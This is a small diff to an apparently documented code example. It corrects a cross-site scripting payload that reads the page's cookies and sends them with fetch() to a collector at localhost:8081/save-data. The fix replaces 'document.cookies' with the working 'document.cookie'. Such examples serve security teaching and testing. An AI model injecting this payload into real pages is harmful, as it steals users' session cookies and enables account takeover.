@@ -3,7 +3,7 @@
 <script>
 'use strict'
 const url = new URL('http://localhost:8081/save-data');
-url.searchParams.set('cookies', encodeURIComponent(document.cookies));
+url.searchParams.set('cookies', encodeURIComponent(document.cookie));
 fetch(url.toString());
 </script>
 ```
